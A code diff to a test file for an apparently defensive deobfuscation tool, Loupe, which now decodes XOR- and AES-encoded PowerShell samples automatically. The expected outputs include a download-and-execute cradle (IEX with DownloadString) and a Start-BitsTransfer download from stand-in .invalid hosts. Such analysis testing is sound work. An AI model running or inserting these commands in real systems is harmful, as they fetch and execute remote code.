@@ -78,7 +78,9 @@ const EXAMPLES = [
     autoReaches: true,
   },
   {
-    // A five-byte key: Loupe's XOR guess tries one-byte keys only.
+    // A five-byte key: Loupe's XOR guess tries one-byte keys only, so the
+    // hand recipe names the key. Auto runs the PowerShell evaluator, which
+    // reads the key and the loop from the script.
     file: 'examples/encoded-payloads/ps-xor-key-loop.ps1',
     style: 'PowerShell -bxor loop with a multi-byte key in the script',
     steps: [
@@ -89,10 +91,12 @@ const EXAMPLES = [
     handEdits: 0,
     expect: "IEX (New-Object Net.WebClient).DownloadString('http://update.example.invalid/stage2.ps1')",
     indicator: 'http://update.example.invalid/stage2.ps1',
-    autoReaches: false,
+    autoReaches: true,
   },
   {
-    // Loupe has no AES step of its own in the analyser.
+    // By hand: the AES step with the key and IV from the script. Auto runs
+    // the PowerShell evaluator, which decrypts with them and puts the code
+    // in place of the Invoke-Expression (in the script, not on its own).
     file: 'examples/encoded-payloads/ps-aes-stage.ps1',
     style: 'PowerShell AES-CBC stage with key and IV in the script',
     steps: [
@@ -103,8 +107,9 @@ const EXAMPLES = [
     ],
     handEdits: 0,
     expect: /^Start-BitsTransfer -Source https:\/\/cdn\.example\.invalid\/update\.exe /,
+    autoExpect: /^Start-BitsTransfer -Source https:\/\/cdn\.example\.invalid\/update\.exe /m,
     indicator: 'https://cdn.example.invalid/update.exe',
-    autoReaches: false,
+    autoReaches: true,
   },
   {
     // By hand: each literal decoded in its place, then the call around it
@@ -170,7 +175,8 @@ for (const ex of EXAMPLES) {
     assert.equal(ex.steps.filter(s => s.edit).length, ex.handEdits);
     // How far Loupe gets on its own.
     const auto = await autoAll(input);
-    const reached = typeof ex.expect === 'string' ? auto.includes(ex.expect) : ex.expect.test(auto);
+    const want = ex.autoExpect || ex.expect;
+    const reached = typeof want === 'string' ? auto.includes(want) : want.test(auto);
     assert.equal(reached, ex.autoReaches, 'Auto ' + (ex.autoReaches ? 'should' : 'should not') + ' reach the payload; it ended with: ' + auto.slice(-200));
   });
 }
